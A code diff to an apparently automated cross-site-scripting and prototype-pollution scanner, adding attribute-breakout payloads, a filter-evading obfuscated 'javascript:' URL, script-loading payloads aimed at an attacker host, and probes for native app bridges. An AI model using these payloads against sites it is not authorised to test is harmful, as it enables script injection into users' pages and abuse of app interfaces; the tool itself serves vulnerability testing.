@@ -32,6 +32,11 @@ NEVER = {"get", "set", "value", "writable", "enumerable", "configurable", "then"
          "toLocaleString", "next", "done", "return", "raw", "zqseed", "zqpolluted"}
 # Of those, the ones an answer really uses as a field. They can't be trapped, so they are tried one by one.
 UNTRAPPED_FIELDS = ("next", "value", "raw", "return")
+# Objects that only exist when a page runs inside an app, and names apps commonly give their own.
+APP_BRIDGES = {"ReactNativeWebView": "a React Native app", "webkit.messageHandlers": "an iPhone or Mac app", "flutter_inappwebview": "a Flutter app",
+               "chrome.webview": "a Windows app (WebView2)", "__TAURI__": "a Tauri app", "__TAURI_INTERNALS__": "a Tauri app", "electronAPI": "an Electron app",
+               "Capacitor": "a Capacitor app", "cordova": "a Cordova app"}
+APP_OBJECT = re.compile(r"(?:\bwindow\s*\.\s*|\bself\s*\.\s*|(?<![\w$.]))([A-Za-z_$][\w$]{0,60}(?:[Bb]ridge|Interface)|(?:[A-Za-z_$][\w$]{0,60})?(?:Android|[Nn]ativeApp|NativeHost)[\w$]*)\s*(?:\?\.|\.)\s*[A-Za-z_$][\w$]*\s*(?:\?\.)?\(")
 DECIDES = re.compile(r"_*(type|typename|kind|event|action|op|cmd|command|method|topic|channel|state|status|mode|variant|role|locale|lang|t|e)", re.I)
 TEXTY = re.compile(r"name|title|desc|bio|about|text|html|content|body|message|comment|label|caption|note|summary|tag|status|reason|headline|subject", re.I)
 SINKY = re.compile(r"html|src|href|url|template|content|text|script|callback|title|body|icon|image|link|code|render|sanitiz", re.I)
@@ -75,6 +80,7 @@ class Hit:
     sink: str
     html: str
     event: dict
+    won: str = ""           # the payload that ran
 
 
 @dataclass
@@ -111,20 +117,34 @@ def top(stack: str) -> str:
     return re.sub(r"(https?://[^\s?#)]*)[?#][^\s)]*?(:\d+:\d+)", r"\1\2", line)
 
 
+def fired(got: Result, mark: str) -> str:
+    """When our script ran: "load" is all by itself, which is worth more than "click on ..."."""
+    e = next((e for e in got.of("exec") if e["mark"] == mark), None)
+    return "" if e is None else f"click on {e['press']}" if e["stage"] == "click" and e.get("press") else e["stage"]
+
+
 def shape_of(message: str) -> str:
     """An error message without our marks or the names in quotes, so the same failure compares equal."""
     return re.sub(r"'[^']{0,60}'|\"[^\"]{0,60}\"|zq\w+(?:<zqi[^>]*>?|<z\w*)?", "*", message)
 
 
-def payloads(kind: str, mark: str) -> list[str]:
+def payloads(kind: str, mark: str, quote: str = "") -> list[str]:
     run = f"__nxexec('{mark}')"
+    if kind == "attr":          # end the attribute and add our own. A hidden field can't have focus, but it can still have a style
+        bare = f"__nxexec(/{mark}/)"
+        if quote.strip():
+            return [f"{mark}{quote}tabindex={quote}1{quote}autofocus={quote}{quote}onfocus={quote}{bare}//",
+                    f"{mark}{quote}style={quote}display:block;content-visibility:auto{quote}oncontentvisibilityautostatechange={quote}{bare}//",
+                    f"{mark}{quote}/contenteditable/autofocus/onfocus={bare}//"]
+        return [f"{mark}{gap}tabindex=1{gap}autofocus{gap}onfocus={bare}//" for gap in (" ", "\x0c")] + ([f"{mark}/contenteditable/autofocus/onfocus={bare}//"] if quote else [])
     if kind == "html":
         return [f"{mark}<img src=x onerror={run}>", f"{mark}\"'></script></textarea></title></style><img src=x onerror={run}>",
                 f"{mark}<b title=\"</textarea></title></style></xmp></noscript></iframe><img src=x onerror={run}>\">x</b>",
                 f"{mark}<b title=\"https://{ATTACKER}/contenteditable/autofocus/onfocus={run}//\">x</b>",
                 f"{mark}&lt;img src=x onerror={run}&gt;"]        # for code that reads text back out of cleaned HTML
     if kind == "url":
-        return [f"javascript:{run}//{mark}"]
+        # Browsers skip control characters in front, case, and tabs inside the word. Checks for "javascript:" often don't.
+        return [f"javascript:{run}//{mark}", f"\x01jAva\tscRipt:{run}//{mark}"]
     if kind == "script-url":
         return [f"https://{ATTACKER}/{mark}.js", f"//{ATTACKER}/{mark}.js", f".{ATTACKER}/{mark}.js", f"@{ATTACKER}/{mark}.js", f"data:text/javascript,{run}", f"https://{ATTACKER}/{mark}/"]
     if kind == "js":
@@ -143,6 +163,8 @@ class Hunt:
         self.inside = inside            # this page is a frame of the one being hunted
         self.frames_missed: list[str] = []
         self.floods: set[str] = set()
+        self.fired: dict[tuple[str, str], str] = {}         # source and payload -> when it ran
+        self.named_seen: set[str] = set()           # of the functions the tester named, the ones this page has
         self.fragile: set[str] = set()              # names that break the page just by existing: "json" in answers
         self.splits = 0
         self.trap_trouble: set[str] = set()
@@ -189,6 +211,7 @@ class Hunt:
             self.lock = self.lock or e
         for e in got.of("locked"):
             self.locked.setdefault(e["stack"].split("\n")[0], e)
+        self.named_seen.update(e["name"] for e in got.of("named"))
         for e in got.of("eval-flood"):
             self.floods.add(e["at"])
         for e in got.of("handler"):
@@ -239,7 +262,7 @@ class Hunt:
             elif r["type"] == "script" and r["where"] in ("host", "path"):
                 self.hits.setdefault((s.mark, "script-url", "script request"), Hit(s, "script-url", "script request", "reaches", {"near": r["url"], "stack": ""}))
 
-    async def sweep(self, what: str, sources: list[Source], *, chunk: int, split: bool = True,
+    async def sweep(self, what: str, sources: list[Source], *, chunk: int, split: bool = True, twice: bool = True,
                     control: Callable[[Plan], None] | None = None, base: Callable[[], Plan] = lambda: Plan(click=True)) -> None:
         """Try many sources per replay, pressing everything. If that breaks the page, split until the culprit is alone.
 
@@ -289,6 +312,21 @@ class Hunt:
         while again:
             batch, again[:] = list(again), []
             await asyncio.gather(*(one(batch[i:i + chunk]) for i in range(0, len(batch), chunk)))
+        # One value can quietly switch off the code that uses another: "disabled" hides "banner". So whatever stayed
+        # silent gets a second go in other company, or alone when there are few.
+        reached, broken = {k[0] for k in self.hits}, set(self.unstable)
+        silent = [s for s in sources if s.mark not in reached and f"{what}: {s.label}" not in broken]
+        if twice and split and chunk > 1 and len(sources) > 1 and silent:
+            groups = max(min(len(silent), 12), -(-len(silent) // chunk))
+
+            async def once_more(group):
+                nonlocal ran
+                plan = base()
+                for s in group:
+                    s.put(plan, self.tag(s, s.niche == "url-value"), False)
+                self.note(await self.go(plan))
+                ran += 1
+            await asyncio.gather(*(once_more(silent[i::groups]) for i in range(groups)))
         self.say(f"  {what:<34} {len(sources):>5} tried  {ran:>3} replays  {sum(k[0] in marks for k in self.hits):>3} reached a sink  {time.time() - began:4.0f}s")
 
     # ------------------------------------------------------------------ learning
@@ -343,6 +381,13 @@ class Hunt:
         for seed in seeds:
             await self.trapped(lambda t, seed=seed: Plan(url=seed, traps=t, click=True), self.words(), self.base)
         words = self.words()        # without the ones that broke it
+        # One name that upsets the page hides what would have been read after it, and which one wins the race changes from
+        # run to run. Smaller groups, cut the other way, find what that hid.
+        # The names that sound like a sink matter most, so they get groups of their own.
+        if len(words) > 1:
+            sinky = [w for w in words if SINKY.search(w) or re.search(r"style|css|class|action|^on[A-Z]|handler|init|config", w, re.I)] if len(words) > 200 else []
+            again = [part[i::8] for part in (words, sinky) for i in range(8)]
+            await asyncio.gather(*(self.go(Plan(url=seeds[0], traps=group, click=True)) for group in again if group))
         runs = [(seed, words[i:i + TRAPS_PER_RUN]) for i in range(0, len(words) or 1, TRAPS_PER_RUN) for seed in seeds]
         got = await self.invent(runs)
         self.stats.update(words=len(every), trap_runs=len(runs), trap_failures=sum(bool(g.failed) for g in got),
@@ -653,10 +698,10 @@ class Hunt:
         # querySelector only sees the first match, so begin with one element per selector that has every attribute.
         # Code that picks one attribute over another needs them apart, so do that next.
         everything = self.markup_sources(shapes, joined=True)
-        await self.sweep("  what their attributes feed", [s for s in everything if s.note["selector"] not in upset], chunk=1500)
+        await self.sweep("  what their attributes feed", [s for s in everything if s.note["selector"] not in upset], chunk=1500, twice=False)
         reached = {self.sources[k[0]].label for k in self.hits if self.sources[k[0]].niche == "markup-gadget"}
         everything = self.markup_sources(shapes)
-        await self.sweep("  the same, one at a time", [s for s in everything if s.note["selector"] not in upset and s.label not in reached], chunk=1500)
+        await self.sweep("  the same, one at a time", [s for s in everything if s.note["selector"] not in upset and s.label not in reached], chunk=1500, twice=False)
         for sel in sorted(upset):
             await self.sweep(f"  {sel[:28]} (upsets the page)", [s for s in everything if s.note["selector"] == sel], chunk=1500, split=False)
 
@@ -712,7 +757,7 @@ class Hunt:
             ("clobbering", self.clobber), ("markup", self.markup),
             ("server ids and urls", lambda: self.sweep("server fields (ids, urls)", rest, chunk=40)),
             ("server fields that pick a branch", lambda: self.sweep("server fields (types, states)", picks, chunk=8)),
-            ("unset options", self.options), ("chains", self.chains)]
+            ("the app around the page", self.in_app), ("unset options", self.options), ("chains", self.chains)]
         self.not_run = [name for name, _ in stages]
         for card, seen, where, evidence in passive.check(self.rec):
             self.add(Signal(card, seen, "lead", where, evidence=evidence))
@@ -726,6 +771,38 @@ class Hunt:
             self.combine()
             saved()
         return self.ranked()
+
+    def bridges(self) -> dict[str, str]:
+        """The app objects this page's code asks for, and which kind of app has them."""
+        code = "\n".join([self.rec.document.text, *self.rec.scripts().values()])
+        found = {name: app for name, app in APP_BRIDGES.items() if re.search(r"(?<![\w$])" + re.escape(name).replace(r"\.", r"\s*(?:\?\.|\.)\s*") + r"(?![\w$])", code)}
+        for name in dict.fromkeys(APP_OBJECT.findall(code)):
+            if name not in found and not re.search(rf"(?:\b(?:var|let|const|function|class)\s+{re.escape(name)}\b|(?<![\w$]){re.escape(name)}\s*=[^=])", code):
+                found[name] = "the app that shows this page"
+        return found
+
+    async def in_app(self) -> None:
+        """Pretend to be the app that shows this page: its bridge object exists, so the code that talks to it runs."""
+        found = self.bridges()
+        if not found:
+            return
+        import asyncio
+        before = {(h.source.label, h.kind, h.sink) for h in self.hits.values()}
+        known = set(self.hits)
+
+        def inside(s: Source) -> Source:
+            def put(plan, text, replace, s=s):
+                s.put(plan, text, replace)
+                plan.bridge = list(found)
+            return self.source(re.match(r"zq([a-z])", s.mark).group(1), s.niche, s.label, put, **s.note, in_app=sorted(set(found.values())))
+        groups = [(what, [inside(s) for s in group], chunk) for what, group, chunk in self.url_sources()]
+        groups.append(("server fields", [inside(s) for s in self.field_sources()[0]], 60))
+        groups.append(("browser storage", [inside(s) for s in self.storage_sources()], 40))
+        await asyncio.gather(*(self.sweep(f"{what}, inside the app", group, chunk=chunk, base=lambda: Plan(click=True, bridge=list(found))) for what, group, chunk in groups if group))
+        for key in set(self.hits) - known:          # the same thing without the app is the better lead
+            h = self.hits[key]
+            if (h.source.label, h.kind, h.sink) in before:
+                del self.hits[key]
 
     async def options(self) -> None:
         def calm(plan):
@@ -752,7 +829,7 @@ class Hunt:
                 s.put(plan, text, replace)
                 plan.unseen = True
             again.append(self.source("o", "proto-gadget", s.label, put, **s.note, crash=True))
-        await self.sweep("  the same, if loops didn't see them", again, chunk=25, control=calm, base=lambda: Plan(click=True, unseen=True))
+        await self.sweep("  the same, if loops didn't see them", again, chunk=25, twice=False, control=calm, base=lambda: Plan(click=True, unseen=True))
         for s in again:
             if any(k[0] == s.mark for k in self.hits):      # what stops it when it's planted the way a link would
                 plan = Plan(click=True)
@@ -876,7 +953,7 @@ class Hunt:
         await self.sweep("missing document properties", self.clobber_sources(on_document, document=True), chunk=20)
         reached = {self.sources[k[0]].label for k in self.hits if self.sources[k[0]].niche == "clobber"}
         again = [*self.clobber_sources([*names, *inner], web=True), *self.clobber_sources(on_document, document=True, web=True)]
-        await self.sweep("  the same, as a web address", [s for s in again if s.label not in reached], chunk=40, control=lambda plan: None, base=lambda: Plan(click=True, traps=others[:TRAPS_PER_RUN]))
+        await self.sweep("  the same, as a web address", [s for s in again if s.label not in reached], chunk=40, twice=False, control=lambda plan: None, base=lambda: Plan(click=True, traps=others[:TRAPS_PER_RUN]))
 
     async def ambient(self) -> None:
         def name(plan, text, _r):
@@ -1048,14 +1125,15 @@ class Hunt:
                         {"said": e["data"][:600], "copied": True, "target": e["target"], "asked_with": ask, "from": e["from"], "stack": e.get("stack", "")}))
 
     # ------------------------------------------------------------------ proof
-    async def attempt(self, s: Source, kind: str, *, csp: bool = True) -> tuple[str | None, list[dict]]:
+    async def attempt(self, s: Source, kind: str, *, csp: bool = True, quote: str = "") -> tuple[str | None, list[dict]]:
         """The first payload that runs, and the CSP blocks met on the way."""
         blocks = []
-        for text in payloads(kind, s.mark):
+        for text in payloads(kind, s.mark, quote):
             plan = Plan(click=True, csp=csp)
             s.put(plan, text, kind in ("url", "script-url"))
             got = await self.go(plan)
-            if any(e["mark"] == s.mark for e in got.of("exec")):
+            if when := fired(got, s.mark):
+                self.fired[s.mark, text] = when
                 edits = [e["edited"] for e in got.of("sink") if e["mark"] == s.mark and e.get("edited")]
                 if edits:
                     s.note["edited"] = edits[0]
@@ -1067,6 +1145,34 @@ class Hunt:
         """CSP blocks the page doesn't have on its own. An inline one is kept: ours and the page's look the same."""
         usual = {(b["directive"], b["blocked"]) for b in self.base.of("csp") if b["blocked"] not in ("inline", "eval", "")}
         return [b for b in got.of("csp") if (b["directive"], b["blocked"]) not in usual]
+
+    async def closable(self, hits: list[Hit]) -> list[Hit]:
+        """Of the values that land in an attribute, the ones that can do something there: end it with a quote (or a
+        space, without quotes) that arrives as it is, or, for an address, be all of it.
+
+        Most can't, so ask about many at once before trying payloads one by one."""
+        import asyncio
+        together: dict[str, list[Hit]] = {}
+        for h in hits:          # two values in one address may replace each other; fields of an answer don't
+            alone = h.source.niche not in ("api-field", "pushed", "storage")
+            together.setdefault(f"{h.kind} {h.source.mark if alone else h.source.niche}", []).append(h)
+        open_: list[Hit] = []
+
+        async def ask(group):
+            plan = Plan(click=True)
+            for h in {h.source.mark: h for h in group}.values():
+                if h.kind == "url":
+                    h.source.put(plan, f"javascript:{h.source.mark}", True)
+                else:
+                    h.source.put(plan, f"{h.source.mark}'\" \x0c<zqi id={h.source.mark}>", False)
+            got = await self.go(plan)
+            for h in group:
+                m = re.escape(h.source.mark)
+                ends = {"'": rf"{m}'", '"': rf"{m}(?:'|&#0*39;|&#x0*27;|&apos;|\\'|%27)?\""}.get(h.event.get("quote", ""), rf"{m}\S{{0,14}}[ \x0c]")
+                if any(e["mark"] == h.source.mark and e["name"] == h.sink and (e.get("start") and "javascript:" in e["near"] if h.kind == "url" else re.search(ends, e["near"])) for e in got.of("sink")):
+                    open_.append(h)
+        await asyncio.gather(*(ask(g[i:i + 40]) for g in together.values() for i in range(0, len(g), 40)))
+        return open_
 
     async def prove(self) -> None:
         import asyncio
@@ -1080,14 +1186,24 @@ class Hunt:
                 return self.add(sig)
             if h.kind == "store":
                 return self.add(self.describe(h, "saved"))
-            if h.kind in ("css", "css-url", "header", "msg-target"):
+            if h.kind in ("css", "css-url", "header", "msg-target", "named"):
                 return self.add(self.describe(h, "reaches"))
+            if h.kind == "bridge":
+                sig = self.describe(h, "reaches")
+                sig.niche = "app-bridge"
+                return self.add(sig)
             if h.kind == "html" and h.html in ("escaped", "encoded"):
                 return self.add(self.describe(h, h.html))
-            ran, blocks = await self.attempt(h.source, h.kind)
+            quote, spot = h.event.get("quote", ""), h.event.get("spot")
+            ran, blocks = await self.attempt(h.source, h.kind, quote=quote)
+            h.won = ran or ""
+            if spot and not ran and not blocks and (h.kind != "url" or h.html == "encoded" or not h.event.get("start")):
+                return              # escaped the right way for that place too; the write itself is already listed
             status = "runs" if ran else "raw" if h.html == "raw" and h.kind == "html" else "cleaned" if h.kind == "html" else "reaches"
             if not ran and blocks:      # something was blocked; it only matters if the payload runs without the policy
-                ran, _ = await self.attempt(h.source, h.kind, csp=False)
+                ran, _ = await self.attempt(h.source, h.kind, csp=False, quote=quote)
+                if spot and not ran:
+                    return
                 status = "csp" if ran else status
             if status == "reaches" and h.kind == "url" and (not h.event.get("start") or h.source.label.startswith(("path segment", "document.referrer"))):
                 # Part of an address whose start someone else chose. Any relative link has the page's path in it, and a
@@ -1096,6 +1212,10 @@ class Hunt:
             sig = self.describe(h, status)
             if ran:
                 sig.evidence["payload"] = ran.replace("__nxexec", "alert")
+                when = self.fired.get((h.source.mark, ran), "")
+                sig.evidence["fires"] = when
+                if when.startswith("click on"):
+                    sig.evidence["needs_step"] = when
                 plan = Plan()
                 h.source.put(plan, sig.evidence["payload"], h.kind in ("url", "script-url"))
                 sig.poc = plan.link or plan.url
@@ -1115,7 +1235,15 @@ class Hunt:
                     del self.hits[key]
             self.judged |= set(fresh)
             fresh = [k for k in fresh if k in self.hits]
-            await asyncio.gather(*(judge(self.hits[k]) for k in fresh))
+            hits = [self.hits[k] for k in fresh]
+            await asyncio.gather(*(judge(h) for h in hits if not h.event.get("spot") and h.html not in ("escaped", "encoded")))
+            # A value that ran as plain HTML needs no second way in through the same write.
+            done = {(h.source.mark, h.sink) for h in self.hits.values() if h.won}
+            spots = [h for h in hits if h.event.get("spot") and (h.source.mark, h.event["via"]) not in done]
+            unsure = [h for h in spots if h.kind == "attr" or h.kind == "url" and not h.event.get("start")]
+            await asyncio.gather(*(judge(h) for h in [*(h for h in spots if h not in unsure), *(await self.closable(unsure) if unsure else [])]))
+            done = {(h.source.mark, h.event["via"]) for h in spots if h.won}
+            await asyncio.gather(*(judge(h) for h in hits if not h.event.get("spot") and h.html in ("escaped", "encoded") and (h.source.mark, h.sink) not in done))
             new = [s for i, s in self.signals.items() if i not in known]
             self.say(f"  {'  proving those':<34} {len(fresh):>5} tried  {self.rp.runs - before:>3} replays  {sum(s.status == 'runs' for s in new):>3} ran script")
             for s in new:
@@ -1190,9 +1318,14 @@ class Hunt:
 
     def describe(self, h: Hit, status: str) -> Signal:
         e, s = h.event, h.source
-        niche = "clean-then-edit" if e.get("edited") or s.note.get("edited") else "template" if h.kind == "template" else s.niche
+        spot = e.get("spot")
+        niche = "clean-then-edit" if e.get("edited") or s.note.get("edited") else "template" if h.kind == "template" else "wrong-escape" if spot and h.html != "raw" or spot and h.kind == "html" else s.niche
         verb = {"html": "is written as HTML", "js": "is run as code", "url": "becomes a link or address", "script-url": "picks a script to load" if e.get("start", True) else "becomes part of a script's address",
-                "css": "is written as CSS", "css-url": "picks a stylesheet", "header": "adds headers to the page's own requests", "msg-target": "picks which site may read this page's messages", "store": "is saved in the browser", "template": "is evaluated as a template"}[h.kind]
+                "css": "is written as CSS", "css-url": "picks a stylesheet", "header": "adds headers to the page's own requests", "msg-target": "picks which site may read this page's messages",
+                "bridge": f"is handed to the app around the page through {h.sink}", "named": f"is passed to {h.sink}", "store": "is saved in the browser", "template": "is evaluated as a template", "attr": ""}[h.kind]
+        if spot:
+            verb = f"lands in {spot}" + {"js": ", which is code", "url": ", which is an address", "html": ", which reads escaped text back into HTML", "attr": " and can end it",
+                                         "script-url": ", which loads a script"}.get(h.kind, "")
         note = {k: v for k, v in s.note.items() if v}
         ev = {"near": e.get("near", ""), "stack": e.get("stack", ""), **note}
         if e.get("edited"):
@@ -1218,18 +1351,18 @@ class Hunt:
         # Easiest for an attacker first: a link or message, then markup, storage, saved data.
         order = ("one-click", "html-injection", "cookie-write", "own-account")
         writers = sorted((w for w in self.writers if not w.numeric and not w.note.get("guarded")), key=lambda w: order.index(w.needs))
-        gadgets = {h.source.label: h for h in sorted(self.hits.values(), key=lambda h: h.kind != "html")
-                   if h.source.niche == "proto-gadget" and not h.source.note.get("crash") and h.kind in ("html", "js", "url", "script-url")}
+        gadgets = {h.source.label: h for h in sorted(self.hits.values(), key=lambda h: (bool(h.won), h.kind != "html"))
+                   if h.source.niche == "proto-gadget" and not h.source.note.get("crash") and h.kind in ("html", "js", "url", "script-url", "attr") and (h.won or not h.event.get("spot"))}
 
         async def join(h):
             for w in writers:
-                for text in payloads(h.kind, h.source.mark):
+                for text in dict.fromkeys([*filter(None, [h.won]), *payloads(h.kind, h.source.mark, h.event.get("quote", ""))]):
                     plan = Plan(click=True)
                     w.put(plan, h.source.label, text)
                     got = await self.go(plan)
-                    if any(x["mark"] == h.source.mark for x in got.of("exec")):
+                    if when := fired(got, h.source.mark):
                         self.add(Signal("proto-chain", f"{spelled_name(w.how, h.source.label)} runs script through {h.source.label!r} and {h.sink}", "runs", self.where,
-                                        h.source.label, h.sink, {"stack": h.event.get("stack", ""), "needs_word": w.needs, **({"needs_step": f"click on {h.event['press']}"} if h.event.get("stage") == "click" and h.event.get("press") else {}), "payload": text.replace("__nxexec", "alert"),
+                                        h.source.label, h.sink, {"stack": h.event.get("stack", ""), "needs_word": w.needs, "fires": when, **({"needs_step": when} if when.startswith("click on") else {}), "payload": text.replace("__nxexec", "alert"),
                                                                  **({**w.note, "shape": plan.send["data"].replace("__nxexec", "alert")} if plan.send else {})},
                                         poc=plan.url.replace("__nxexec", "alert") if plan.url else None))
                         return
@@ -1408,6 +1541,8 @@ class Hunt:
             plan = Plan(click=True, csp=csp)
             s.put(plan, payload, True)
         plan.watch = payload[:14]
+        if evidence.get("in_app"):
+            plan.bridge = list(self.bridges())
         got = await self.go(plan)
         return {"payload": payload, "ran": bool(got.of("exec")), "failed": got.failed,
                 "link": plan.link or plan.url, "message": next((e["data"] for e in got.of("sent")), None),
@@ -1417,13 +1552,16 @@ class Hunt:
 
     # ------------------------------------------------------------------ results
     def add(self, s: Signal) -> None:
+        if self.rp.no_csp and s.status == "runs":
+            s.status = "csp"
+            s.evidence["policy_off"] = True
         old = self.signals.get(s.id)
         if old is None or STEP[s.status] < STEP[old.status]:
             self.signals[s.id] = s
 
     def ranked(self) -> list[Signal]:
         # A page fact is only a place to look; something that reached a sink is ahead of it.
-        solo = {"api-field", "pushed", "url-value", "message", "proto-chain", "template", "clean-then-edit", "window-name", "path-traversal"}
+        solo = {"api-field", "pushed", "url-value", "message", "proto-chain", "template", "clean-then-edit", "wrong-escape", "window-name", "path-traversal"}
         return sorted(self.signals.values(), key=lambda s: (STEP[s.status] - 0.5 * bool(s.combines) - (s.niche == "proto-chain") + 3 * (" failed:" in s.evidence.get("before", "")) + 0.4 * (s.niche not in solo) + 0.3 * bool(s.evidence.get("invented")), s.niche, s.title))
 
     def options_read(self) -> list[dict]:
@@ -1439,7 +1577,9 @@ class Hunt:
     def coverage(self) -> dict:
         doc = CARDS  # every niche has a card; the report names what was not tested
         return {"replays": self.rp.runs, "failed_replays": dict(self.failed), "unanswered_requests": dict(self.unanswered.most_common()),
-                "recording_gaps": self.rec.gaps, "eval_floods": sorted(self.floods), "trap_trouble": sorted(self.trap_trouble), "stages_not_run": self.not_run, "bodies_missing_from_capture": self.rec.missing_bodies, "broke_the_page_alone": self.unstable, "unset_options_read": self.options_read(),
+                "recording_gaps": self.rec.gaps, "eval_floods": sorted(self.floods), "trap_trouble": sorted(self.trap_trouble), "no_csp": self.rp.no_csp,
+                "own_code_blocked": any(b["blocked"] in ("inline", "eval") for b in self.base.of("csp")), "named_missing": [n for n in self.rp.named if n not in self.named_seen],
+                "named_quiet": [n for n in self.rp.named if n in self.named_seen and not any(h.kind == "named" and h.sink.startswith(n + "()") for h in self.hits.values())], "stages_not_run": self.not_run, "bodies_missing_from_capture": self.rec.missing_bodies, "broke_the_page_alone": self.unstable, "unset_options_read": self.options_read(),
                 "nodes": {"live": self.rec.live_nodes, "replay": self.base.final.get("nodes")}, "niches": len(doc), **self.stats,
                 "exhaustive": False,
                 "not_covered": ["values the page hashes or re-encodes", "binary WebSocket messages",
